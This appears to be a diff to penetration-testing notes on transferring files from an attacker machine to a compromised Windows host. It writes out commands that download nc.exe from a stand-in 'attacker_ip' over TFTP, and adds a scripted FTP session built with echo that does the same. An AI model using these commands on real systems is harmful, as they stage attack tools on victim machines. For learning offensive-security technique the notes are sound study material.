@@ -20,6 +20,17 @@ In victim, to get files from attacker
 * tftp -i Attacker_ip get nc.exe
 
 ### 3.2 Use FTP to transfer files 
+* Default in most of Windows. But in interactive mode!
+* Must use ftp -s:file_containing_ftp_commands
+
+In victim PC, use "echo" to create a file with FTP commands
+* echo open attacker_ip 21> ftp.txt
+* echo USER ftp_user >> ftp.txt
+* echo ftp>> ftp.txt
+* echo bin >> ftp.txt
+* echo GET nc.exe >> ftp.txt
+* echo bye >> ftp.txt
+* ftp -v -n -s:ftp.txt
 
 ### 3.3 Use VBScript to transfer files
 
